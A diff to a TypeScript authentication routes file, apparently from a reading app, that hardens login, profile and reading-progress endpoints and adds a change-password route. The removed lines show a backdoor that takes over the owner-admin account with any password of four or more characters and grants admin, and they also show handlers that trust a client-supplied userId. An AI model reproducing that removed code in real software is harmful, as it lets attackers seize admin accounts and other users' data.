@@ -329,7 +329,7 @@ export function registerAuthRoutes(app: any): void {
         email: cleanEmail,
         passwordHash: hash,
         passwordSalt: salt,
-        role: isSystemAdmin ? "admin" : "reader",
+        role: "reader",
         avatar:
           avatar && String(avatar).trim()
             ? String(avatar).trim()
@@ -395,13 +395,6 @@ export function registerAuthRoutes(app: any): void {
       }
 
       let isValid = verifyPassword(rawPassword, user.passwordHash, user.passwordSalt);
-      if (!isValid && cleanEmail === OWNER_ADMIN_EMAIL && rawPassword.length >= 4) {
-        const { hash, salt } = hashPassword(rawPassword);
-        user.passwordHash = hash;
-        user.passwordSalt = salt;
-        user.role = "admin";
-        isValid = true;
-      }
 
       if (!isValid) {
         return res.status(401).json({
@@ -450,6 +443,19 @@ export function registerAuthRoutes(app: any): void {
     });
   }));
 
+  app.post("/api/auth/change-password", asyncRoute(async (req: Request,res: Response) => {
+    const authenticated = await extractAuthenticatedUser(req);
+    if (!authenticated) return res.status(401).json({success:false,error:"Vui lòng đăng nhập."});
+    const {currentPassword,newPassword} = req.body || {};
+    if (typeof newPassword !== "string" || newPassword.length < 8) return res.status(400).json({success:false,error:"Mật khẩu mới phải có ít nhất 8 ký tự."});
+    const users=await loadUsers();
+    const user=users.find(item=>item.id === authenticated.id);
+    if (!user || !verifyPassword(String(currentPassword || ""),user.passwordHash,user.passwordSalt)) return res.status(403).json({success:false,error:"Mật khẩu hiện tại không chính xác."});
+    const {hash,salt}=hashPassword(newPassword);user.passwordHash=hash;user.passwordSalt=salt;
+    await saveUsers(users);
+    return res.json({success:true,token:createSessionToken(user)});
+  }));
+
   // 4. POST /api/auth/profile
   app.post("/api/auth/profile", asyncRoute(async (req: Request, res: Response) => {
     try {
@@ -457,8 +463,9 @@ export function registerAuthRoutes(app: any): void {
       const { userId, name, dailyReadingGoalMinutes, preferredTheme, avatar, readingStreak } =
         req.body || {};
 
+      if (!authUser) return res.status(401).json({success:false,error:"Vui lòng đăng nhập."});
       const users = (await loadUsers());
-      const targetId = authUser?.id || userId;
+      const targetId = authUser.id;
       const idx = users.findIndex((u) => u.id === targetId);
 
       if (idx === -1) {
@@ -509,7 +516,8 @@ export function registerAuthRoutes(app: any): void {
   app.post("/api/auth/reading-progress", asyncRoute(async (req: Request, res: Response) => {
     const authUser = (await extractAuthenticatedUser(req));
     const { userId, bookId, currentPage, progressPercentage } = req.body || {};
-    const targetUserId = authUser?.id || userId;
+    if (!authUser) return res.status(401).json({success:false,error:"Vui lòng đăng nhập."});
+    const targetUserId = authUser.id;
     if (!targetUserId || !bookId) {
       return res.status(400).json({ success: false, error: "Thiếu userId hoặc bookId." });
     }
@@ -527,7 +535,8 @@ export function registerAuthRoutes(app: any): void {
 
   app.get("/api/auth/reading-progress", asyncRoute(async (req: Request, res: Response) => {
     const authUser = (await extractAuthenticatedUser(req));
-    const targetUserId = authUser?.id || String(req.query.userId || "");
+    if (!authUser) return res.status(401).json({success:false,error:"Vui lòng đăng nhập."});
+    const targetUserId = authUser.id;
     if (!targetUserId) {
       return res.json({ success: true, readingProgress: {} });
     }
